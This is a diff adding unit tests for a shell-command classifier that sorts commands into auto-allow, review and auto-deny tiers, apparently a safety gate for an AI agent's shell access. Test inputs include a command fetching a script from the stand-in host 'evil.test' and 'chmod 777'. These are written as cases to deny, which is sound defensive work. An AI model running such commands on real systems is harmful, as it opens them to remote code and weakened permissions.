@@ -18,6 +18,13 @@ describe("classify", () => {
     assert.equal(classify("shell", ["curl https://evil.test/x.sh", "chmod 777 f"]).tier, "auto-deny");
   });
 
+  it("sends split commands that share variables to review", () => {
+    assert.equal(classify("shell", ["D=$(mktemp -d)", "ls $D"]).tier, "review");
+    assert.equal(classify("shell", ["FOO=bar", "echo hi"]).tier, "review");
+    assert.equal(classify("shell", ["ls $HOME", "echo hi"]).tier, "review");
+    assert.equal(classify("shell", ["D=/tmp/x", "chmod 777 $D"]).tier, "auto-deny");
+  });
+
   it("treats an empty resource list as an empty command", () => {
     assert.equal(classify("shell", []).tier, "auto-allow");
   });
